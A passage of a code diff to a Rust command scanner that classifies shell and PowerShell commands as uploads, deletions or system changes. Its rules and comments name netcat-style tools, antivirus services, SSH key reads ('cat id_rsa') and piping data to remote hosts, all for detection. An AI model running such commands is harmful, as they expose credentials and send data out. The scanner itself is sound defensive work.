-                let pattern = value_of(&args, &["-name", "-iname"]).unwrap_or("*");
-                let targets: Vec<String> = if roots.is_empty() { vec![format!("./{pattern}")] } else { roots.iter().map(|r| format!("{}/{pattern}", r.trim_end_matches('/'))).collect() };
+                // Every name it looks for, but not those it leaves out (`! -name x`).
+                let left_out = |k: usize| k > 0 && matches!(l_args[k - 1].as_str(), "!" | "-not");
+                let mut names: Vec<&str> = (1..args.len()).filter(|k| matches!(l_args[k - 1].as_str(), "-name" | "-iname") && !left_out(k - 1)).map(|k| args[k].as_str()).collect();
+                if names.is_empty() {
+                    names.push("*");
+                }
+                let targets = in_each(if roots.is_empty() { &["."] } else { &roots }, &names);
                 if has(&args, &["-delete"]) {
                     targets.iter().for_each(|t| self.delete_path(t, true));
                 }
                 if let Some(k) = l_args.iter().position(|a| matches!(a.as_str(), "-exec" | "-execdir" | "-ok")) {
-                    let inner: Vec<String> = args[k + 1..].iter().take_while(|a| !matches!(a.as_str(), ";" | "+")).map(|a| a.replace("{}", &targets[0])).collect();
-                    let s = Seg { words: inner, ..Default::default() };
-                    self.segment(&s, sh, depth + 1, "", None, downloads);
+                    let inner: Vec<&String> = args[k + 1..].iter().take_while(|a| !matches!(a.as_str(), ";" | "+")).collect();
+                    let (len, uses) = inner.iter().fold((0, 0), |(n, u), a| (n + a.len() + 1, u + a.matches("{}").count()));
+                    for t in &targets {
+                        if !self.vars.spend(len + uses * t.len()) {
+                            self.hit(Category::Disguised, Medium, "run a command that is too long to check to the end", &whole);
+                            break;
+                        }
+                        let words = inner.iter().map(|a| a.replace("{}", t)).collect();
+                        self.segment(&Seg { words, ..Default::default() }, sh, depth + 1, "", None, downloads);
+                    }
                 }
                 flow.names = targets.clone();
                 flow.lists = targets;
@@ -2472,7 +2853,10 @@ impl Look<'_> {
                 });
                 scan = false;
             }
-            "git" => self.git(&args, &l_args),
+            "git" => {
+                self.git(&args, &l_args);
+                used = git_names(&args);
+            }
             "ren" | "rename" | "rename-item" | "rni" if !(sh == Sh::Bash && p == "rename") => {
                 // The new name lies in the folder of the old one.
                 let new = if p.contains('-') || sh == Sh::Ps { ps_param(&args, "newname") } else { None }.or(ops.get(1).copied());
@@ -2516,10 +2900,9 @@ impl Look<'_> {
                     ops.push(dest);
                 }
                 if let Some((dest, sources)) = ops.split_last().filter(|(_, s)| !s.is_empty()) {
-                    // "host:folder" is another computer; "C:\x" is a drive.
-                    let remote = |o: &str| o.split_once(':').is_some_and(|(h, _)| h.len() > 1 && !h.contains(['/', '\\'])) || o.starts_with("\\\\") || o.starts_with("//");
+                    let remote = |o: &str| other_computer(o, sh);
                     if remote(dest) && !sources.iter().all(|s| remote(s)) {
-                        self.hit(Category::Upload, Medium, "send files to another computer", dest);
+                        self.hit(Category::Upload, Medium, TO_A_COMPUTER, dest);
                     } else if !remote(dest) {
                         // `-m 755`, `-e ssh`: the value of an option is no file.
                         let takes = copy_takes(p);
@@ -2609,7 +2992,7 @@ impl Look<'_> {
                 flow.saves = targets.iter().map(|t| t.to_string()).collect();
                 used = targets;
             }
-            "sc" if sh == Sh::Ps && !words.first().is_some_and(|f| f.to_ascii_lowercase().ends_with(".exe")) => {
+            "sc" if sh == Sh::Ps && !SC_CHANGES.contains(&sub(&l_args).as_str()) && !words.first().is_some_and(|f| f.to_ascii_lowercase().ends_with(".exe")) => {
                 for t in &ops {
                     self.write_path(t);
                 }
@@ -2649,6 +3032,12 @@ impl Look<'_> {
                     sending = self.transfer(p, &args, &ops, downloads, &mut flow);
                 }
             }
+            // `tar cz . | ssh host "cat > x"`, `ssh host sh < file`: what comes in goes there.
+            "ssh" if piped_in || seg.ins.iter().any(|i| !null_device(i)) => {
+                if let Some(host) = args.get(options(&args, SSH_TAKES, false)) {
+                    self.hit(Category::Upload, Medium, "send files to another computer with ssh", host);
+                }
+            }
             "nc" | "ncat" | "netcat" | "telnet" | "ftp" | "sftp" | "tftp" => {
                 if let Some(host) = ops.first() {
                     self.site(host, if piped_in || !seg.ins.is_empty() { Sending::Data } else { Sending::Nothing }, quiet);
@@ -2667,7 +3056,7 @@ impl Look<'_> {
                     _ => s.starts_with("gist create"),
                 };
                 if up {
-                    self.hit(Category::Upload, Medium, "send files to an online service", &whole);
+                    self.hit(Category::Upload, Medium, TO_A_SERVICE, &whole);
                 }
             }
             "base64" | "xxd" | "openssl" => flow.decodes = l_args.iter().any(|a| matches!(a.as_str(), "-d" | "--decode" | "-r" | "-di")) || (p == "base64" && has(&args, &["-D"])),
@@ -2691,7 +3080,7 @@ impl Look<'_> {
             }
             _ => {
                 if !self.installer(p, &l_args, &whole, quiet) {
-                    self.system(p, &l_args, &whole, sh);
+                    self.system(p, &l_args, &whole);
                 }
             }
         }
@@ -2702,14 +3091,20 @@ impl Look<'_> {
             }
         }
         if scan {
-            let reader = READERS.contains(&p);
+            // `git grep x -- '*.env'` opens the files it names, as grep does.
+            let greps = p == "git" && sub(&l_args) == "grep";
+            let reader = greps || READERS.contains(&p);
+            let (filters, args) = split_filters(p, &args);
+            let ops: Vec<&str> = operands(&args, p).into_iter().skip(usize::from(greps)).collect();
             // The first word after grep, findstr or Select-String is what to look for, not a
-            // file (unless `-Pattern` already said what to look for).
-            let pattern = (matches!(p, "grep" | "rg" | "findstr" | "select-string" | "sls" | "sed" | "awk") && !has(&args, &["-pattern"])).then(|| ops.first().copied()).flatten();
+            // file (unless an option already said what to look for).
+            let finds = greps || matches!(p, "grep" | "rg" | "findstr" | "select-string" | "sls" | "sed" | "awk");
+            let pattern = (finds && !told_what_to_find(p, &args)).then(|| ops.first().copied()).flatten();
+            let hidden = self.not_shown(p, w, &args, pattern);
             let mut key_next = false;
             for a in &args {
                 // "ssh -i key": the key is used to log in, not read out.
-                if std::mem::take(&mut key_next) || used.contains(&a.as_str()) || Some(a.as_str()) == pattern {
+                if std::mem::take(&mut key_next) || used.contains(&a.as_str()) || hidden.contains(&a.as_str()) || Some(a.as_str()) == pattern {
                     continue;
                 }
                 key_next = a == "-i" && matches!(p, "scp" | "sftp" | "rsync" | "git");
@@ -2718,9 +3113,24 @@ impl Look<'_> {
             if reader {
                 // A reader opens a bare name too ("cd ~/.ssh && cat id_rsa"), and searches a
                 // folder it is given, or the files that come through the pipe.
-                for o in ops.iter().filter(|o| Some(**o) != pattern) {
+                let named: Vec<String> = ops.iter().filter(|o| Some(**o) != pattern && !hidden.contains(o)).map(|o| o.to_string()).collect();
+                // With a file filter only the files it takes.
+                let picked = if filters.is_empty() { vec![] } else { super::search_paths(&named, &filters) };
+                for o in &named {
                     self.read_path(o);
-                    self.search_path(o);
+                    if picked.is_empty() {
+                        self.search_path(o);
+                    }
+                }
+                if p == "rg" && has(&args, &["--files"]) {
+                    // It only prints their names.
+                    flow.names.extend(picked.iter().flat_map(|o| super::paths::alternatives(o).unwrap_or_default()));
+                } else {
+                    for o in &picked {
+                        self.read_path(o);
+                        self.read_each(o);
+                        self.search_path(o);
+                    }
                 }
                 // (Only where the pipe carries files and not their names: PowerShell, xargs.)
                 let takes_files = matches!(p, "select-string" | "sls" | "get-content" | "gc") || words.first().is_some_and(|f| program(f) == "xargs");
@@ -2738,9 +3148,10 @@ impl Look<'_> {
             flow.names = w.to_vec();
             flow.text = flow.text.or_else(|| Some(w.join(" ")));
         }
-        if !gets.is_empty() && (flow.fetches || !flow.names.is_empty()) {
+        let file = self.contacts && !gets.is_empty() && prints_a_file(w);
+        if !gets.is_empty() && (flow.fetches || file || !flow.names.is_empty()) {
             self.vars.sure = Sure::No;
-            gets.iter().filter(|_| flow.fetches).for_each(|g| self.vars.set(g, &fetched(w)));
+            gets.iter().filter(|_| flow.fetches || file).for_each(|g| self.vars.set(g, &fetched(w)));
             for (name, v) in gets.iter().flat_map(|g| flow.names.iter().map(move |v| (g, v))) {
                 self.vars.set(name, v);
             }
@@ -2878,11 +3289,18 @@ impl Look<'_> {
         let flag = |short: char, long: &str| rest.iter().any(|a| a == long || (a.starts_with('-') && !a.starts_with("--") && a.contains(short)));
         // Work that was never committed cannot be copied first and does not come back.
         let all = "throw away every change in the project that is not committed";
+        // The letters of `clean`: what follows an `e` is a pattern (`-e.env` is no `-n`).
+        let clean = |short: char, long: &str| rest.iter().any(|a| a == long || (a.starts_with('-') && !a.starts_with("--") && a.split('e').next().is_some_and(|o| o.contains(short))));
+        let forced = clean('f', "--force") || l.iter().any(|a| a.contains("clean.requireforce=") && !a.ends_with("true"));
         match rest.first().map(String::as_str).unwrap_or("") {
-            "clean" if flag('f', "--force") && !flag('n', "--dry-run") => {
+            "clean" if forced && !clean('n', "--dry-run") => {
                 let named: Vec<&str> = match args.iter().position(|a| a == "--") {
                     Some(k) => args[k + 1..].iter().map(String::as_str).collect(),
-                    None => args.iter().skip_while(|a| !a.eq_ignore_ascii_case("clean")).skip(1).filter(|a| !a.starts_with('-')).map(String::as_str).collect(),
+                    // (`-e .env` names what stays.)
+                    None => {
+                        let kept = kept_by_clean(args);
+                        args.iter().skip_while(|a| !a.eq_ignore_ascii_case("clean")).skip(1).map(String::as_str).filter(|a| !a.starts_with('-') && !kept.contains(a)).collect()
+                    }
                 };
                 discard(Discard::Clean, named, self);
                 self.hit(Category::Delete, Medium, "delete the files in the project that git does not track", &whole)
@@ -2998,6 +3416,9 @@ impl Look<'_> {
                 }
             }
         }
+        // What a file holds goes out with the address, or with a header that is no sign-in.
+        let carries = args.iter().zip(l).any(|(a, l)| (a.contains("$(") || a.contains('`')) && !l.starts_with("authorization") && holds_a_file(a));
+        let sends = if carries && sending == Sending::Nothing { Sending::Data } else { sending };
         if matches!(p, "bitsadmin" | "certutil") {
             out = ops.last().filter(|o| !o.contains("://")).map(|o| o.to_string());
         }
@@ -3006,7 +3427,7 @@ impl Look<'_> {
         }
         let url = ops.iter().find(|o| o.contains("://")).or(ops.iter().find(|o| o.contains('.') && !o.contains('\\') && Some(**o) != out.as_deref())).copied();
         if let Some(u) = url.filter(|u| !u.contains("://")) {
-            self.site(&format!("http://{u}"), sending, false);
+            self.site(&format!("http://{u}"), sends, false);
         }
         match &out {
             Some(file) => {
@@ -3020,7 +3441,7 @@ impl Look<'_> {
             }
             None => flow.fetches = sending == Sending::Nothing,
         }
-        sending
+        sends
     }
 
     /// Package managers and installers. True: `p` is one.
@@ -3041,7 +3462,7 @@ impl Look<'_> {
             ("npm" | "pnpm" | "yarn" | "bun", "exec" | "dlx" | "x") | ("npx" | "bunx" | "pnpx" | "uvx", _) => (Some(Low), runs.as_str()),
             // A dry run only shows what would be published.
             ("npm" | "pnpm" | "yarn" | "bun" | "cargo", "publish") if !has(l, &["--dry-run"]) => {
-                self.hit(Category::Upload, Medium, "publish this project to an online registry", whole);
+                self.hit(Category::Upload, Medium, TO_A_REGISTRY, whole);
                 (None, "")
             }
             ("npm" | "pnpm" | "yarn" | "bun", _) => (None, ""),
@@ -3081,7 +3502,7 @@ impl Look<'_> {
     }
 
     /// Commands that change Windows (or a Unix system) itself.
-    fn system(&mut self, p: &str, l: &[String], whole: &str, sh: Sh) {
+    fn system(&mut self, p: &str, l: &[String], whole: &str) {
         let s = sub(l);
         let text = l.join(" ");
         let antivirus = ["windefend", "sense", "wscsvc", "mpssvc", "securityhealthservice", "msmpeng", "mpdefendercoreservice"].iter().any(|n| text.contains(n));
@@ -3109,8 +3530,7 @@ impl Look<'_> {
             "register-scheduledtask" | "new-scheduledtask" | "set-scheduledtask" | "unregister-scheduledtask" | "disable-scheduledtask" => m(self, "change the tasks Windows runs by itself"),
             "crontab" if !has(l, &["-l"]) => m(self, "change the tasks this computer runs by itself"),
             "systemctl" | "launchctl" | "service" | "update-rc.d" if l.iter().any(|a| matches!(a.as_str(), "enable" | "disable" | "start" | "stop" | "restart" | "mask" | "load" | "unload" | "bootstrap")) => m(self, "change a system service"),
-            // In PowerShell `sc` writes a file; `sc.exe` is the program that changes services.
-            "sc" if (sh != Sh::Ps || whole.to_ascii_lowercase().contains("sc.exe")) && matches!(s.as_str(), "create" | "config" | "delete" | "stop" | "start" | "failure" | "sdset") => service(self),
+            "sc" if SC_CHANGES.contains(&s.as_str()) => service(self),
             "new-service" | "set-service" | "stop-service" | "start-service" | "remove-service" | "restart-service" | "suspend-service" => service(self),
             "net" | "net1" => match s.as_str() {
                 "user" | "localgroup" | "group" if l.len() > 2 || has(l, &["/add", "/delete"]) => m(self, "change user accounts"),
